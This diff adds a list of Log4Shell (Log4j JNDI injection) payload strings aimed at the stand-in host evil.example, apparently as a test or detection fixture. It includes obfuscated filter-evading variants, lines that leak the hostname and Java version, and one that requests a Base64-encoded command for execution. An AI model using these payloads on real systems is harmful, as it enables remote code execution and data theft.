@@ -1,0 +1,15 @@
+${jndi:ldap://evil.example/a}
+${jndi:ldaps://evil.example:1389/a}
+${jndi:rmi://evil.example:1099/a}
+${jndi:dns://evil.example/a}
+${jndi:iiop://evil.example/a}
+${jndi:${lower:l}${lower:d}a${lower:p}://evil.example/a}
+${${lower:jndi}:${lower:ldap}://evil.example/a}
+${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://evil.example/a}
+${${env:BARFOO:-j}ndi${env:BARFOO:-:}${env:BARFOO:-l}dap${env:BARFOO:-:}//evil.example/a}
+${jndi:${env:ENV_NAME:-l}${env:ENV_NAME:-d}ap://evil.example/a}
+${${upper:j}${upper:n}${upper:d}${upper:i}:ldap://evil.example/a}
+${jndi:ldap://127.0.0.1:1389/${sys:java.version}}
+${jndi:ldap://${env:HOSTNAME}.evil.example/a}
+${j${k8s:k5:-ND}i${sd:k5:-:}ldap://evil.example/a}
+${jndi:ldap://evil.example/Basic/Command/Base64/aWQ=}
